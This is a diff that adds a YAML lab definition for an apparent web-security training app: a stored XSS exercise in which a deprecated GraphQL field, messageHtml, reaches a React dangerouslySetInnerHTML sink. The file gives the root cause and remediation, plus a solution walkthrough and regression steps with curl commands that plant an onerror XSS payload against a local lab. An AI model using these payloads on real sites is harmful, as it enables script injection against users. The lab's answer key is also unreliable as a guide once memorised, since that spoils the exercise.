@@ -1,0 +1,104 @@
+id: graphql-deprecated-html
+order: 52
+title: A deprecated input field found by introspection
+category: graphql-api
+technique: framework
+api: graphql
+api_entry:
+  type: GraphQL API
+  endpoint: /graphql
+  docs: introspection
+difficulty: intermediate
+summary: The home page's Kudos widget (React) loads recent kudos from the GraphQL API.
+description: |
+  The **Kudos** card on everyone's home page is a React widget that loads recent kudos from `/graphql`. Kudos are
+  plain text now, but the API has been around for a while. Read the whole schema, including what it no longer
+  advertises.
+
+  Make script run when **Priya Shah** opens her home page.
+application:
+  feature: Kudos widget on the home page (React, GraphQL query recentKudos)
+  route: /dashboard
+  method: POST /graphql giveKudos (store) → POST /graphql recentKudos (read by the widget) → React render
+vulnerable_input:
+  source: GraphQL mutation argument (deprecated input field)
+  name: giveKudos(input).messageHtml
+output_context: React dangerouslySetInnerHTML (kudos message in the home page widget)
+sink: KudosMessage in client/kudos.jsx renders messageHtml with dangerouslySetInnerHTML
+cwe:
+  primary: CWE-79
+  related:
+    - id: CWE-477
+      name: Use of Obsolete Function
+learning_objectives:
+  - Ask introspection for deprecated fields (includeDeprecated) — they are hidden by default.
+  - See that a deprecated field still works until it is removed from the server.
+  - Follow a GraphQL field into a React sink.
+prerequisites:
+  - Completed "React dangerouslySetInnerHTML with Markdown messages".
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: An alert() dialog opens while Priya views her home page (/dashboard).
+  marker: dialog
+  delivery: stored
+  victim: priya.shah
+  route_pattern: ^/dashboard$
+  victim_steps:
+    - login: victim
+    - goto: /dashboard
+    - wait: 2000
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset graphql-deprecated-html). New kudos are removed.
+  control_api: 'POST /control/activate {"labId": "graphql-deprecated-html", "profile": "vulnerable"}'
+implementation:
+  files:
+    - services/app/src/graphql/schema.js
+    - services/app/src/client/kudos.jsx
+  region: lab:graphql-deprecated-html
+  vulnerable: giveKudos still stores the deprecated messageHtml, and the widget renders it with dangerouslySetInnerHTML.
+  secure: The deprecated field is accepted but ignored, and the widget renders the plain-text message only.
+  secure_reference: services/app/src/graphql/schema.js and services/app/src/client/kudos.jsx (#region lab:graphql-deprecated-html, secure branches)
+  data_flow:
+    - 'Discovery: __type(name: "KudosInput") { inputFields(includeDeprecated: true) { name isDeprecated } }'
+    - 'Source: mutation { giveKudos(input: {to: "priya.shah", message: "…", messageHtml: "<img …>"}) { id } }'
+    - 'Storage: kudos.message_html'
+    - 'Read: query { recentKudos { message messageHtml } } from the home page widget'
+    - 'Sink: <div className="kudos-message"> with dangerouslySetInnerHTML set to __html: kudos.messageHtml'
+  root_cause: >-
+    Deprecation only hides a field from documentation. The server kept storing it and the widget kept rendering
+    it as HTML, so the old formatted-HTML path stayed open to any client.
+  remediation: >-
+    Remove deprecated fields from the server (or make them do nothing) when the client stops using them, and
+    never render API text as HTML without sanitising it.
+hints:
+  - Read KudosInput with introspection. Then read it again asking for deprecated fields too.
+  - What does the home page widget ask the API for?
+  - Give kudos with the deprecated field set.
+solution:
+  payload: '<img src=x onerror=alert(document.domain)>'
+  walkthrough: |
+    1. `{ __type(name: "KudosInput") { inputFields { name } } }` lists `to`, `message`, `theme`, `cardHtml`.
+       With deprecated fields:
+       ```
+       curl -X POST http://localhost:8280/graphql -H "Authorization: Bearer $KEY" -H "Content-Type: application/json" \
+         -d '{"query":"{ __type(name: \"KudosInput\") { inputFields(includeDeprecated: true) { name isDeprecated deprecationReason } } }"}'
+       ```
+       `messageHtml` appears, deprecated ("Formatting moved to the client").
+    2. The widget on `/dashboard` queries `recentKudos { … message messageHtml … }`.
+    3. Give kudos with it:
+       ```
+       curl -X POST http://localhost:8280/graphql -H "Authorization: Bearer $KEY" -H "Content-Type: application/json" \
+         -d '{"query":"mutation { giveKudos(input: {to: \"priya.shah\", message: \"Thanks!\", messageHtml: \"<img src=x onerror=alert(document.domain)>\"}) { id } }"}'
+       ```
+    4. Run the victim simulation: Priya's home page renders the widget and the kudos runs.
+regression:
+  attacker_steps:
+    - login: attacker
+    - goto: /kudos
+    - api:
+        method: POST
+        path: /graphql
+        json:
+          query: 'mutation { giveKudos(input: {to: "priya.shah", message: "Thanks for the quick review!", messageHtml: "<img src=x onerror=alert(document.domain)>"}) { id } }'
